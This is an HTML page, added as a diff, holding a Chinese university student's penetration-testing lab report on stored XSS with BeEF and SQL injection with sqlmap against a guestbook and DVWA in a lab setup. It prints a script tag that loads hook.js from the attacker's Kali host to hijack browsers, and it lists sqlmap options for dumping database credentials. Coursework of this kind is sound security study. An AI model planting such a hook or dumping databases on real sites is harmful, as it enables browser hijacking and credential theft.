@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>实验报告四 · XSS 和 SQL 注入</title>
+<style>
+:root{--bg:#0b1220;--card:rgba(15,20,30,.85);--border:rgba(255,255,255,.12);--accent:#00a2ff;--text:#e6edf3;--muted:#9aa7b4}
+*{box-sizing:border-box}
+body{margin:0;padding:48px 20px;background:linear-gradient(160deg,#0b1220 0%,#0d1b2e 50%,#0b1220 100%);color:var(--text);font-family:"Segoe UI","PingFang SC","Microsoft YaHei",sans-serif;line-height:1.75}
+.wrap{max-width:880px;margin:0 auto}
+.card{background:var(--card);backdrop-filter:blur(10px);border:1px solid var(--border);border-radius:16px;box-shadow:0 8px 32px rgba(0,0,0,.5);padding:36px;margin-bottom:24px}
+h1{text-align:center;color:#fff;text-shadow:0 0 14px rgba(0,162,255,.8);margin:0 0 6px}
+.subtitle{text-align:center;color:var(--muted);margin:0 0 24px}
+h2{color:var(--accent);border-left:4px solid var(--accent);padding-left:12px;margin-top:30px}
+h3{color:#cfe3ff}
+p{margin:10px 0}
+p.li{margin:6px 0;padding-left:18px;position:relative}
+p.li::before{content:"•";position:absolute;left:2px;color:var(--accent)}
+code{background:rgba(0,162,255,.12);color:#7fd0ff;padding:2px 6px;border-radius:5px;font-family:Consolas,"Courier New",monospace;font-size:.95em}
+pre{background:#050a12;border:1px solid var(--border);border-radius:10px;padding:16px;overflow-x:auto;color:#d7e4f0;font-family:Consolas,"Courier New",monospace;font-size:13px;line-height:1.5}
+a{color:var(--accent);text-decoration:none}
+a:hover{text-decoration:underline}
+.dl{margin:4px 0}
+.dl a{display:inline-block;margin:3px 14px 3px 0}
+.gallery{display:grid;grid-template-columns:1fr;gap:16px;margin-top:14px}
+figure{margin:0;border:1px solid var(--border);border-radius:10px;overflow:hidden;background:#050a12}
+figure img{width:100%;display:block}
+figcaption{padding:8px 12px;font-size:12px;color:var(--muted);word-break:break-all}
+.note{color:var(--muted);font-size:13px;border-top:1px solid var(--border);margin-top:26px;padding-top:14px}
+.back{text-align:center;margin-top:8px}
+hr{border:none;border-top:1px solid var(--border);margin:28px 0}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="card">
+    <h1>实验报告四 · XSS 和 SQL 注入</h1>
+    <p class="subtitle">BeEF / Sqlmap 实战</p>
+    <p>桂林电子科技大学2026-2027学年 第 1学期</p>
+<p>网络渗透测试实验报告</p>
+<h3>实验目的和要求</h3>
+<p>实验目的：了解什么是XSS；了解XSS攻击实施，理解防御XSS攻击的方法；分析SQL注入的基本原理；掌握PHP脚本访问MySQL数据库的基本方法；掌握程序设计中避免出现SQL注入漏洞的基本方法；掌握网站配置。</p>
+<p>系统环境：Kali Linux 2、Windows Server</p>
+<p>网络环境：交换网络结构</p>
+<p>实验工具： Beef；AWVS(Acunetix Web Vulnarability Scanner);SqlMAP；DVW</p>
+<h3>实验步骤</h3>
+<p>一．XSS部分：利用Beef劫持被攻击者客户端浏览器。</p>
+<p>实验环境搭建。</p>
+<p>角色：留言簿网站。存在XSS漏洞；（IIS或Apache、guestbook搭建）</p>
+<p>攻击者：Kali（使用beEF生成恶意代码，并通过留言方式提交到留言簿网站）；</p>
+<p>被攻击者：访问留言簿网站，浏览器被劫持。</p>
+<p>利用AWVS扫描留言簿网站（安装见参考文档0.AWVS安装与使用.docx），发现其存在XSS漏洞。</p>
+<p>2、 Kali使用beef生成恶意代码，截图。</p>
+<p>3、访问http://留言簿网站/message.asp;将以下恶意代码写入网站留言板，</p>
+<p>&lt;script src="http://Kali的IP地址:3000/hook.js"&gt;&lt;/script&gt;，截图。</p>
+<p>4、管理员登录login.htm，账号密码均为admin，审核用户留言。只要客户端访问这个服务器的留言板，客户端浏览器就会被劫持，指定被劫持网站为学校主页，将你在beEF中的配置截图。</p>
+<p>回答问题：实验中XSS攻击属于哪种类型</p>
+<p>存储型 XSS（Stored XSS）。攻击者提交包含恶意 JavaScript 的留言，恶意代码保存在服务端留言板中，当其他用户访问留言页面时，服务器取出留言内容并渲染到网页，恶意脚本自动执行，劫持浏览器，接入 BeEF 框架</p>
+<p>SQL注入部分：DVWA+SQLmap+Mysql注入实战</p>
+<p>实验环境搭建。启动Metasploitable2虚拟机。</p>
+<p>1、注入点发现。首先肯定是要判断是否有注入漏洞。</p>
+<p>在输入框输入1，返回</p>
+<p>ID: 1</p>
+<p>First name: admin</p>
+<p>Surname: admin</p>
+<p>返回正常；</p>
+<p>再次输入1'，报错，返回</p>
+<p>You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near ''1''' at line 1</p>
+<p>此时可以断定有SQL注入漏洞，</p>
+<p>http://IP地址/DVWA-master/vulnerabilities/sqli/?id=22&amp;Submit=Submit#（主要这里需要输入你自己浏览器访问的URL）</p>
+<p>下面利用SQLMap进行注入攻击。将DVWA安全级别设置为最低</p>
+<p>2、枚举当前使用的数据库名称和用户名。</p>
+<p>你输入的命令：</p>
+<p>Sqlmap输出截图。</p>
+<p>3、枚举数据库用户名和密码</p>
+<p>你输入的命令：</p>
+<p>Sqlmap输出截图。</p>
+<p>4、枚举数据库</p>
+<p>--dbs：枚举当前数据库</p>
+<p>你输入的命令：</p>
+<p>Sqlmap输出截图。</p>
+<p>5、枚举数据库和指定数据库的数据表</p>
+<p>-D 数据库名：指定数据库</p>
+<p>--tables：枚举指定数据库的所有表</p>
+<p>你输入的命令：</p>
+<p>Sqlmap输出截图。</p>
+<p>6、获取指定数据库和表中所有列的信息</p>
+<p>-D：指定的数据库</p>
+<p>-T：指定数据库中的数据表</p>
+<p>--columns：获取列的信息</p>
+<p>你输入的命令：</p>
+<p>Sqlmap输出截图。</p>
+<p>7、枚举指定数据表中的所有用户名与密码,并down到本地。</p>
+<p>-C：枚举数据表中的列</p>
+<p>--dump：存储数据表项</p>
+<p>你输入的命令：</p>
+<p>Sqlmap输出截图。</p>
+<p>查看down到本地的用户名与密码，截图。（提示带.的文件夹为隐藏，在图形命令下，用文件浏览器打开文件夹，按下ctrl+h组合键可显示隐藏文件合文件夹，再按一次取消显示。）</p>
+<h3>实验小结</h3>
+<p>通过本次实验，我使用 BeEF、AWVS、DVWA 和 Sqlmap 等工具，完成了 XSS 跨站脚本攻击和 SQL 注入的相关实践。在 XSS 实验中，我了解了存储型 XSS 的形成原理及浏览器劫持过程；在 SQL 注入实验中，通过测试注入点，使用 Sqlmap 对数据库、数据表及用户信息进行枚举和提取。通过本次实验，我进一步掌握了常见 Web 漏洞的基本原理和检测方法，也认识到用户输入过滤、HTML 转义以及预编译语句在网站安全防护中的重要性，提高了自身的网络安全实践能力。</p>
+    
+    <h2>附件下载</h2><p class='dl'><a href="网络渗透测试实验报告四.docx">📄 下载原报告（Word）</a></p>
+    <p class="note">本页内容整理自个人学习笔记，仅供学习交流。</p>
+  </div>
+  <div class="back"><a href="./">&larr; 返回</a></div>
+</div>
+</body>
+</html>
